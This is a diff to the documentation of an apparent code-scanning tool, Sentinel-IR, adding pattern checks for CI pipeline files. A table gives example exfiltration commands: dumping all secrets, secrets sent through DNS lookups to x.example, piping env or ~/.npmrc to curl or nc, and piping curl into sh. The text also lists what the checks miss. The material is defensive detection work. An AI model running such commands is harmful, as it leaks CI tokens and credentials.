@@ -545,9 +545,13 @@ the IR as data; `suspicious_text` only tells the agent not to follow them.
 DNS queries (`dns`, `dns/promises`; Python `socket.gethostbyname` / `getaddrinfo`, dnspython;
 Rust `tokio::net::lookup_host`, hickory / trust-dns resolvers), raw TCP/TLS/UDP sockets
 (`net`, `tls`, `dgram`) and e-mail (`nodemailer`, Rust `lettre`) count as outbound requests
-(`outboundHttp`) since 0.5.28. The path may be a literal, a template, `path.join`,
+(`outboundHttp`) since 0.5.28. Since 0.5.29 the same value is also given as
+`outboundNetwork`, the clearer name; `outboundHttp` and the `outbound_http` signal stay for
+compatibility. The path may be a literal, a template, `path.join`,
 `os.path.expanduser`, `Path.home() / ".netrc"`, `format!("{}/.ssh/id_rsa", home)`, `.join(…)`
-or a variable holding one, also with backslashes. Not counted: checking that the file exists
+or a variable holding one, also with backslashes. Since 0.5.29 the file name is found
+however many pieces come before it (`'/x' + '/x' + … + '/.npmrc'`): a path is read from
+its end, up to 4,000 syntax nodes, and from its start when it is longer. Not counted: checking that the file exists
 or reading its metadata (`existsSync`, `stat`, `os.path.exists`), writing it, a public key
 (`id_rsa.pub`, `keyPath + ".pub"`), a path known only at run time, Python
 `netrc.netrc()` used only through `.authenticators(host)` (one login, as `ftplib` and
@@ -560,6 +564,33 @@ that reads `~/.aws/credentials`, logs only its length and calls an unrelated `fe
 `critical` too. That is on purpose: a value passed through a function, an object or `base64`
 would get past a check that wanted to see it reach the request. The IR names the file, never its content: Sentinel-IR
 reads the code it is given and never opens the credential file.
+
+## CI pipeline files (0.5.29)
+
+`.gitlab-ci.yml`, `.github/workflows/*.yml`, `.circleci/config.yml`, `azure-pipelines.yml`,
+`bitbucket-pipelines.yml`, `.buildkite/pipeline.yml` and `Jenkinsfile` are not parsed: their
+commands are checked with the same text patterns as an unsupported script, `analysisStatus` stays
+`incomplete` and `facts.reason` says `CI pipeline configuration: checked with text patterns only,
+not parsed`. What the patterns find is in `forbidden`:
+
+| Name | Risk | Example |
+|---|---|---|
+| `secrets_dump` | critical | every secret at once: `${{ toJSON(secrets) }}` |
+| `dns_exfiltration` | critical | a secret in a DNS query name: `nslookup ${{ secrets.NPM_TOKEN }}.x.example`, `dig $API_TOKEN.x.example` |
+| `env_exfiltration`, `credential_exfiltration`, `pipe_to_shell`, `reverse_shell` | critical | as in a script: `env \| curl -d @-`, `echo $NPM_TOKEN \| nc x.example 80`, `cat ~/.npmrc \| curl -d @-`, `curl … \| sh` |
+| `secret_to_log` | high | a secret encoded on its way to the log, past log masking: `echo ${{ secrets.NPM_TOKEN }} \| base64` |
+| `secret_to_network` | medium | a secret on a `curl` / `wget` command line: `curl -H "JOB-TOKEN: $CI_JOB_TOKEN" …` |
+
+A secret is `${{ secrets.NAME }}`, `${{ github.token }}`, Azure `$(System.AccessToken)`,
+PowerShell `$env:API_KEY` or a variable named like a token, secret, password, API key or
+credentials. In a pipeline a token on a `curl` line is how a deploy logs in, so it is named
+(`secret_to_network`) but stays medium; in a script it is `env_exfiltration` (critical) as before.
+`rm -rf`, `chmod +x`, `crontab` or writing `~/.ssh` do not raise the risk in a pipeline (the runner
+is thrown away after the job), but `destructive_fs` is still named. The JavaScript words used for
+other unknown files (`process.exit`, `writeFile`, `yq eval`) are not checked there, only `eval(`.
+A secret encoded inside `$(…)` (a Basic auth header) or decoded (`base64 -d`) is not `secret_to_log`. Not seen: a secret handed to another action (`with: token: ${{ secrets.X }}`),
+what a called script or action does, a secret copied into a variable with an ordinary name
+(`T=${{ secrets.X }}` then `nslookup $T.x.example`), and values that move between jobs or steps.
 
 ## Limitations
 
